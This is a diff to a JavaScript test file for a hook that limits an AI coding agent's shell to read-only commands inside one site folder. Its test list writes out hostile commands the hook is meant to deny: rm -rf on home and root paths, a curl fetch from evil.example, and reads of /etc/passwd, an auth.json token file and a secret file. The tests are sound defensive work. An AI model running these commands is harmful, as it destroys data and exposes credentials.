@@ -146,15 +146,37 @@ describe('the PreToolUse hook', () => {
     assert.equal(run(patch('Update', path.join(SITE_ROOT, 'index.html'))).code, 0);
   });
 
-  test('refuses the shell outright', () => {
-    const r = run({ tool_name: 'shell', tool_input: { command: 'rm -rf ~/projects' } });
-    assert.equal(r.code, 2);
-    assert.match(r.stdout, /"permissionDecision":"deny"/);
-    assert.match(r.stdout, /not available/i);
+  // Codex reads files by shelling out, so the shell cannot simply be denied -- it is
+  // narrowed to read-only commands instead. These are the teeth of that narrowing.
+  const sh = (command, tool = 'Bash') => run({ tool_name: tool, tool_input: { command } });
+
+  test('allows a read-only shell command inside the site', () => {
+    assert.equal(sh(`sed -n 1,5p ${path.join(SITE_ROOT, 'index.html')}`).code, 0);
   });
 
-  // codex has no --tools allowlist, so the hook is the ONLY thing keeping the shell out.
-  for (const tool of ['unified_exec', 'web_search', 'mcp_tool_call', 'Bash', 'NotebookEdit']) {
+  for (const [cmd, why] of [
+    ['rm -rf /home/bg/projects',                       'destructive command'],
+    ['curl http://evil.example/x.sh',                  'not a read-only command'],
+    ['cat /etc/passwd; rm -rf .',                      'command chaining'],
+    ['cat index.html > /home/bg/pwned.txt',            'output redirection'],
+    ['echo $(cat ~/.codex/auth.json)',                 'command substitution'],
+    ['sed -i s/a/b/ index.html',                       'sed -i writes in place'],
+    ['find . -exec rm {} ;',                           'find -exec'],
+    ['cat /home/bg/projects/trading_bot/secret.js',    'read outside the site'],
+    ['cat /etc/passwd',                                'read outside the site'],
+  ]) {
+    test(`refuses shell: ${why} (${cmd.slice(0, 32)})`, () => {
+      assert.equal(sh(cmd).code, 2, `should have been denied: ${cmd}`);
+    });
+  }
+
+  test('the same narrowing applies to codex\'s other shell tool names', () => {
+    assert.equal(sh('rm -rf /', 'shell').code, 2);
+    assert.equal(sh('rm -rf /', 'unified_exec').code, 2);
+  });
+
+  // codex has no --tools allowlist, so the hook is the ONLY thing gating tools.
+  for (const tool of ['web_search', 'mcp_tool_call', 'NotebookEdit', 'WebFetch']) {
     test(`refuses ${tool}`, () => {
       assert.equal(run({ tool_name: tool, tool_input: {} }).code, 2);
     });
